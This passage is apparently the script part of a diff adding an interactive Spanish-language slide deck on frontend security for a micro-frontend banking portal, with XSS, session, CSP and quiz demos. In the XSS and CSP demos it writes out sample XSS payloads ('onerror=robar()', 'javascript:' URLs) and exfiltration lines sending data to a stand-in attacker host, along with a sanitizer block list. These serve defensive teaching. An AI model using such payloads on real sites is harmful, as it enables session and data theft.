+    if(location.hash !== '#' + (n+1)) history.replaceState(null, '', '#' + (n+1));
+    if(s.id === 'quiz' && !quizStarted){ quizStarted = true; renderQuiz(); }
+  }
+
+  document.addEventListener('keydown', function(e){
+    var t = e.target;
+    var typing = t && (t.tagName === 'INPUT' || t.tagName === 'TEXTAREA');
+    if(typing){ if(e.key === 'Escape') t.blur(); return; }
+    if(e.key === 'ArrowRight' || e.key === 'PageDown' || (e.key === ' ' && t.tagName !== 'BUTTON')){ e.preventDefault(); go(current+1); }
+    else if(e.key === 'ArrowLeft' || e.key === 'PageUp'){ e.preventDefault(); go(current-1); }
+    else if(e.key === 'Home'){ go(0); }
+    else if(e.key === 'End'){ go(slides.length-1); }
+    else if(e.key === 'f' || e.key === 'F'){ toggleFull(); }
+    else if(e.key === 'r' || e.key === 'R'){ go(current, true); }
+  });
+  document.getElementById('prev').onclick = function(){ go(current-1); };
+  document.getElementById('next').onclick = function(){ go(current+1); };
+  function toggleFull(){ if(document.fullscreenElement) document.exitFullscreen(); else document.documentElement.requestFullscreen().catch(function(){}); }
+  document.getElementById('full').onclick = toggleFull;
+  window.addEventListener('hashchange', function(){ var n = parseInt(location.hash.slice(1),10); if(n) go(n-1); });
+
+  function bump(el){ el.classList.remove('bump'); void el.offsetWidth; el.classList.add('bump'); }
+  function $(id){ return document.getElementById(id); }
+  function elegir(box, attr, val){ box.querySelectorAll('['+attr+']').forEach(function(b){ var on = b.getAttribute(attr) === val; b.classList.toggle('sel', on); b.setAttribute('aria-pressed', on); }); }
+  function el(tag, cls, txt){ var e = document.createElement(tag); if(cls) e.className = cls; if(txt !== undefined) e.textContent = txt; return e; }
+
+  /* ---------- simulador de fallas ---------- */
+  var sim = { pagos:'ok', reportes:'ok', limite:'si' };
+  function simPinta(){
+    document.querySelectorAll('[data-sim]').forEach(function(b){ elegir(b, 'data-v', sim[b.getAttribute('data-sim')]); });
+    var app = $('sim-app'); app.textContent = '';
+    var caidos = ['pagos','reportes'].filter(function(r){ return sim[r] === 'caido'; });
+    if(caidos.length && sim.limite === 'no'){
+      var v = el('div','blk'); v.style.cssText = 'flex:1;border-color:var(--red);align-items:center;justify-content:center'; v.append(el('p','muted lead','(pantalla en blanco)')); app.append(v);
+      $('sim-txt').textContent = 'Sin límite, React desmonta todo el árbol. Un 404 en ' + caidos.join(' y ') + ' deja al usuario sin portal.'; return;
+    }
+    [['pagos','Pagos','3 pagos registrados hoy'],['reportes','Reportes','Ventas de diciembre: S/ 6 626.40']].forEach(function(r){
+      var e = sim[r[0]], d = el('div','blk'); d.style.flex = '1';
+      d.style.borderColor = e === 'ok' ? 'var(--cyan)' : e === 'lento' ? 'var(--amber)' : 'var(--red)';
+      d.append(el('h3','',e === 'caido' ? r[1] + ' no está disponible' : r[1]), el('p','soft lead', e === 'ok' ? r[2] : e === 'lento' ? 'Cargando… (fallback de Suspense)' : 'El resto del portal funciona con normalidad.'));
+      app.append(d); });
+    $('sim-txt').textContent = caidos.length === 2 ? 'Los dos remotos cayeron. El usuario conserva la sesión, la navegación y un botón para reintentar.' : caidos.length ? 'El límite de error atrapa la falla de ' + caidos[0] + ' y muestra un respaldo. El otro remoto ni se entera.' : (sim.pagos === 'lento' || sim.reportes === 'lento') ? 'Suspense muestra el esqueleto solo en la sección que espera.' : 'Todo disponible. Prueba a tumbar un remoto y luego quita el límite.';
+  }
+  document.querySelectorAll('[data-sim] .btn').forEach(function(b){ b.onclick = function(){ sim[b.parentNode.getAttribute('data-sim')] = b.getAttribute('data-v'); simPinta(); }; });
+  simPinta();
+
+  /* ---------- XSS: DOMParser no ejecuta nada ---------- */
+  var xss = { modo:'jsx' }, xin = $('xss-in');
+  function xssPinta(){
+    elegir($('xss-modo'), 'data-m', xss.modo);
+    var v = xin.value, dom = $('xss-dom'), res = $('xss-res');
+    var doc = new DOMParser().parseFromString(v, 'text/html'), malo = [];
+    doc.querySelectorAll('*').forEach(function(n){
+      if(/^(SCRIPT|IFRAME|OBJECT|EMBED|STYLE|LINK|META|BASE)$/.test(n.tagName) && v.toLowerCase().indexOf('<' + n.tagName.toLowerCase()) >= 0){ malo.push('<' + n.tagName.toLowerCase() + '>'); n.remove(); return; }
+      Array.prototype.slice.call(n.attributes).forEach(function(at){
+        if(/^on/i.test(at.name) || /^\s*(javascript|data):/i.test(at.value)){ malo.push(at.name); n.removeAttribute(at.name); } });
+    });
+    if(xss.modo === 'jsx'){
+      dom.textContent = v.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+      res.textContent = 'Seguro. React lo inserta como texto: se ve tal cual lo escribieron.'; res.style.color = 'var(--cyan)';
+    } else if(xss.modo === 'html'){
+      dom.textContent = v;
+      res.textContent = malo.length ? 'Peligro. El navegador lo interpreta como HTML y puede ejecutar: ' + malo.join(', ') : 'No hay código esta vez, pero cualquiera puede guardar uno mañana.'; res.style.color = malo.length ? 'var(--red)' : 'var(--amber)';
+    } else {
+      dom.textContent = doc.body.innerHTML;
+      res.textContent = malo.length ? 'Seguro. Se quitó: ' + malo.join(', ') + '. El formato permitido se conserva.' : 'Seguro. No había nada que quitar.'; res.style.color = 'var(--cyan)';
+    }
+  }
+  document.querySelectorAll('#xss-ej .btn').forEach(function(b){ b.onclick = function(){ xin.value = b.getAttribute('data-x'); xssPinta(); }; });
+  document.querySelectorAll('#xss-modo .btn').forEach(function(b){ b.onclick = function(){ xss.modo = b.getAttribute('data-m'); xssPinta(); }; });
+  xin.addEventListener('input', xssPinta); xin.value = '<img src=x onerror=robar()>'; xss.modo = 'html'; xssPinta();
+
+  /* ---------- sesión ---------- */
+  var SES = {
+    ls:{ f:['Sí','Sí','No aplica','Hasta que alguien lo borre'], p:'Un XSS se lleva el token y lo usa desde otra máquina.', c:"localStorage.setItem('token', token)\n\n// cualquier script de la página, y cualquier remoto:\nlocalStorage.getItem('token')" },
+    mem:{ f:['Con más esfuerzo','No','No aplica','Hasta recargar'], p:'Mejor, pero al recargar hay que pedir otro token, y el refresh termina en una cookie HttpOnly.', c:"let token = null\n\n// al recargar: POST /refresh\n// con su propia cookie HttpOnly" },
+    ck:{ f:['No','Sí','Necesaria','Lo decide el servidor'], p:'La opción para banca: sesión corta, en el servidor, fuera del alcance de los scripts.', c:"Set-Cookie: __Host-sesion=…;\n  HttpOnly; Secure;\n  SameSite=Strict; Path=/" }
+  };
+  function sesPinta(k){
+    elegir($('ses-op'), 'data-s', k); var t = $('ses-t'); t.textContent = '';
+    [['Pregunta','Respuesta']].concat(['¿Un XSS puede leerlo?','¿Sobrevive a una recarga?','¿Protección CSRF?','¿Cuánto dura?'].map(function(q,i){ return [q, SES[k].f[i]]; })).forEach(function(r,i){
+      var d = el('div'); d.style.gridTemplateColumns = '1.1fr 1fr'; if(i) d.style.fontSize = '27px';
+      var a = el('span','',r[1]); if(i){ a.style.color = 'var(--cyan)'; if(i === 1) a.style.color = k === 'ck' ? 'var(--cyan)' : k === 'ls' ? 'var(--red)' : 'var(--amber)'; }
+      d.append(el('span','',r[0]), a); t.append(d); });
+    $('ses-p').textContent = SES[k].p; $('ses-c').textContent = SES[k].c;
+  }
+  document.querySelectorAll('#ses-op .btn').forEach(function(b){ b.onclick = function(){ sesPinta(b.getAttribute('data-s')); }; });
+  sesPinta('ls');
+
+  /* ---------- CSP ---------- */
+  var CSP = [
+    ['remoteEntry.js desde localhost:5301', 1, 'script-src incluye ese origen. Si agregas un remoto, también agregas su origen aquí.'],
+    ['<script src="https://cdn-atacante.com/x.js">', 0, 'script-src no incluye ese origen.'],
+    ['<img src=x onerror="robar()">', 0, 'La imagen se pide, pero el onerror es código en línea y script-src no tiene unsafe-inline.'],
+    ['fetch("https://atacante.com?d=" + datos)', 0, 'connect-src solo permite el propio origen y los remotos. Limita la fuga aunque el código llegue a correr.'],
+    ['location = "https://atacante.com?d=" + datos', 1, 'Pasa. La CSP no controla la navegación: reduce el impacto, pero no reemplaza a escapar los datos.'],
+    ['<iframe src="tu-portal"> en otra página', 0, "frame-ancestors 'none' impide que te incrusten."]
+  ];
+  function cspPinta(i){
+    Array.prototype.forEach.call($('csp-op').children, function(b,k){ b.style.borderColor = k === i ? 'var(--cyan)' : ''; b.setAttribute('aria-pressed', k === i); });
+    var v = $('csp-v'); v.textContent = CSP[i][1] ? 'Lo permite' : 'Lo bloquea'; v.style.color = i === 4 ? 'var(--amber)' : CSP[i][1] ? 'var(--cyan)' : 'var(--red)'; $('csp-t').textContent = CSP[i][2];
+  }
+  CSP.forEach(function(r,i){ var b = el('button','opt',r[0]); b.type = 'button'; b.style.cssText = 'min-height:68px;font-size:23px'; b.onclick = function(){ cspPinta(i); }; $('csp-op').append(b); });
+  cspPinta(0);
+
+  /* ---------- 15 quiz ---------- */
+  var quizStarted = false;
+  var qz = { i:0, pts:0, done:false };
+  var Q = [
+    { q:'El CDN de pagos responde 404. ¿Qué ve el usuario?', code:'<Suspense fallback={<Esqueleto />}>\n  <Pagos />\n</Suspense>', o:['El esqueleto para siempre','Todo el portal en blanco','Un mensaje de error de Suspense'], ok:1, e:'Suspense cubre la espera, no la falla. Sin un límite de error, React desmonta el árbol completo.' },
+    { q:'Aparece "Invalid hook call" solo dentro del remoto. ¿Qué revisas primero?', code:"shared: {\n  react: { … },\n}", o:['El orden de los hooks en el host','Que react y react-dom sean singleton en ambos','La CSP'], ok:1, e:'Si funciona aislado y falla dentro del host, lo más probable es que haya dos copias de React.' },
+    { q:'¿Qué debería recibir el remoto de pagos?', code:'<Pagos ??? />', o:['El store global del host','El token de la sesión','La sesión pública, el idioma y un callback'], ok:2, e:'Solo lo transversal. El token no hace falta: la cookie viaja sola a /api.' },
+    { q:'En React 19, ¿cómo escuchas el evento "exportado" del Web Component?', code:'<reportes-comercio\n  ???={(e) => ver(e.detail)}\n/>', o:['onExportado','onexportado','Solo con addEventListener'], ok:1, e:'on más el nombre exacto del evento, respetando mayúsculas. onExportado escucharía "Exportado".' },
+    { q:'¿Cuál ofrece el mayor aislamiento para contenido de un tercero?', code:'// un proveedor externo\n// que no controlas', o:['Web Component con Shadow DOM','Module Federation','iframe con otro origen y sandbox'], ok:2, e:'Los otros dos ejecutan su código con los permisos de tu página. Shadow DOM solo encapsula estilos y estructura.' },
+    { q:'¿Qué pasa con este enlace en React 19?', code:"const web = 'javascript:robar()'\n\n<a href={web}>Mi web</a>", o:['Ejecuta robar() al hacer clic','React lo bloquea','React quita el enlace'], ok:1, e:'React 19 reemplaza la URL por una que lanza un error. Igual hay que validar: un https de phishing sí pasa.' },
+    { q:'La sesión está en una cookie HttpOnly. ¿Un XSS sigue siendo grave?', code:'Set-Cookie: __Host-sesion=…;\n  HttpOnly; Secure', o:['No, la cookie no se puede leer','Sí, puede operar como el usuario'], ok:1, e:'No se lleva la sesión, pero sus fetch salen desde tu página con la cookie incluida.' },
+    { q:'¿Qué protege a este endpoint de una solicitud hecha con curl?', code:"{rol === 'supervisor' &&\n  <button>Anular</button>}\n\nPOST /api/pagos/P-1/anular", o:['El botón oculto','La CSP','La comprobación del rol en la API'], ok:2, e:'curl no usa tu interfaz ni aplica CSP. Solo el servidor puede rechazarlo.' },
+    { q:'Un formulario en otro sitio hace POST a tu API. ¿Qué cabecera lo delata?', code:'POST /api/pagos\nCookie: …\n???: cross-site', o:['Sec-Fetch-Site','Referrer-Policy','X-Content-Type-Options'], ok:0, e:'La agrega el navegador y la página no puede cambiarla. Origin queda como respaldo.' },
+    { q:'npm audit dice "0 vulnerabilities". ¿Qué sabes?', code:'$ npm audit\nfound 0 vulnerabilities', o:['Las dependencias son seguras','No hay fallas publicadas para tus versiones'], ok:1, e:'Un paquete malicioso recién publicado no aparece. Por eso también esperas unos días y revisas los scripts de instalación.' }
+  ];
+  function renderQuiz(){
+    var p = Q[qz.i]; qz.done = false;
+    document.getElementById('qz-n').textContent = qz.i + 1;
+    document.getElementById('qz-t').textContent = Q.length;
+    document.getElementById('qz-q').textContent = p.q;
+    document.getElementById('qz-code').textContent = p.code;
+    document.getElementById('qz-res').hidden = true;
+    var box = document.getElementById('qz-opts'); box.innerHTML = '';
+    p.o.forEach(function(t,k){
+      var b = document.createElement('button'); b.type = 'button'; b.className = 'opt'; b.textContent = t;
+      b.style.animation = 'a-right .5s var(--ease) both'; b.style.animationDelay = (k*90) + 'ms';
+      b.onclick = function(){
+        if(qz.done) return; qz.done = true;
+        var bien = k === p.ok;
+        box.children[p.ok].classList.add('ok');
+        if(!bien) b.classList.add('bad');
+        Array.prototype.forEach.call(box.children, function(x){ x.disabled = true; });
+        if(bien){ qz.pts += 100; var pts = document.getElementById('qz-pts'); pts.textContent = qz.pts + ' pts'; bump(pts); }
+        var ver = document.getElementById('qz-ver'); ver.textContent = bien ? 'Correcto' : 'No exactamente'; ver.style.color = bien ? 'var(--cyan)' : 'var(--red)';
+        document.getElementById('qz-exp').textContent = p.e;
+        document.getElementById('qz-next').textContent = qz.i === Q.length-1 ? 'Volver a empezar' : 'Siguiente pregunta';
+        var res = document.getElementById('qz-res'); res.hidden = false; res.style.animation = 'a-up .5s var(--ease) both';
+      };
+      box.appendChild(b);
+    });
+  }
+  document.getElementById('qz-next').onclick = function(){
+    if(qz.i === Q.length-1){ qz.i = 0; qz.pts = 0; document.getElementById('qz-pts').textContent = '0 pts'; } else qz.i++;
+    renderQuiz();
+    var code = document.getElementById('qz-code'), q = document.getElementById('qz-q');
+    [code,q].forEach(function(el){ el.style.animation = 'none'; void el.offsetWidth; el.style.animation = 'a-up .5s var(--ease) both'; });
+  };
+
+  var start = parseInt(location.hash.slice(1),10);
+  go(start ? start-1 : 0);
+})();
+</script>
+</body>
+</html>
